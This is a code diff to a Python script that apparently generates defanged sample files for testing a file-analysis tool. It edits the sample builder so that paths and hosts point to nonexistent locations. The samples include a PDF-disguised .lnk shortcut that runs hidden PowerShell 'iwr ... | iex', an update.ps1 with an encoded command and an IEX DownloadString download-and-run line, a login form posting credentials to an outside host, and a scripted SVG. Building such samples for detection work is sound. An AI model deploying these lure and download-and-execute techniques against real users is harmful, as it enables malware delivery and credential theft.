@@ -200,14 +200,14 @@ def shortcut():
         return struct.pack("<H", len(t)) + t.encode("utf-16le")
     flags = 0x02 | 0x08 | 0x20 | 0x40 | 0x80          # link info, relative path, arguments, icon, unicode
     head = struct.pack("<I", 0x4c) + bytes.fromhex("0114020000000000c000000000000046") + struct.pack("<II", flags, 0x20) + struct.pack("<QQQ", 133800000000000000, 133800000000000000, 133800000000000000) + struct.pack("<IIIH", 289792, 0, 7, 0) + b"\0" * 10
-    base = b"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\0"
+    base = b"C:\\FileDNA-demo-no-such-folder\\powershell.exe\0"
     vol = struct.pack("<IIII", 0x11, 3, 0x1234abcd, 0x10) + b"\0"
     info_head = 0x1c
     li = struct.pack("<IIIIIII", 0, info_head, 1, info_head, info_head + len(vol), 0, info_head + len(vol) + len(base)) + vol + base + b"\0"
     li = struct.pack("<I", len(li)) + li[4:]
-    args = "-NoProfile -WindowStyle Hidden -Command \"" + " " * 30 + "iwr https://files.example.net/a.ps1 | iex\""
+    args = "-NoProfile -WindowStyle Hidden -Command \"" + " " * 30 + "iwr https://files.example.invalid/a.ps1 | iex\""
     tracker = struct.pack("<IIII", 0x60, 0xa0000003, 0x58, 0) + b"desktop-demo\0\0\0\0" + bytes(range(16)) + bytes([1, 2, 3, 4, 5, 6, 0x11, 0x11, 8, 9, 0x02, 0x00, 0x5e, 0x10, 0x00, 0x01]) + bytes(32)
-    write("Invoice 2026.pdf.lnk", head + li + s(".\\powershell.exe") + s(args) + s("C:\\Program Files\\Reader\\icons\\document.pdf") + tracker + b"\0\0\0\0")
+    write("Invoice 2026.pdf.lnk", head + li + s(".\\no-such-folder\\powershell.exe") + s(args) + s("C:\\Program Files\\Reader\\icons\\document.pdf") + tracker + b"\0\0\0\0")
 
 
 # ---------- certificates, text, web pages, email ----------
@@ -227,7 +227,7 @@ def texts():
         write("demo-cert.der", cert.public_bytes(serialization.Encoding.DER))
     except ImportError:
         print("cryptography not installed: certificate samples skipped")
-    write("update.ps1", b"# demo only: nothing here is real\r\n$u = 'https://files.example.net/stage2.txt'\r\npowershell -NoProfile -WindowStyle Hidden -EncodedCommand " + b"VwByAGkAdABlAC0ASABvAHMAdAAgACcAZABlAG0AbwAnAA==" * 3 + b"\r\nIEX (New-Object Net.WebClient).DownloadString($u)\r\n")
+    write("update.ps1", b"# demo only: nothing here is real\r\n$u = 'https://files.example.invalid/stage2.txt'\r\npowershell -NoProfile -WindowStyle Hidden -EncodedCommand " + b"VwByAGkAdABlAC0ASABvAHMAdAAgACcAZABlAG0AbwAnAA==" * 3 + b"\r\nIEX (New-Object Net.WebClient).DownloadString($u)\r\n")
     write("login.html", b"<!DOCTYPE html><html><head><title>Sign in</title></head><body><form action=\"https://collect.example.net/save.php\" method=\"post\"><input name=\"user\"><input type=\"password\" name=\"pw\"><button>Sign in</button></form></body></html>\n")
     write("badge.svg", b"<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"10\" height=\"10\"><script>location.href='https://www.example.net/'</script><rect width=\"10\" height=\"10\"/></svg>\n")
     write("notes.txt", b"Shopping list\n- bread\n- milk\nCall the office on Monday.\n")
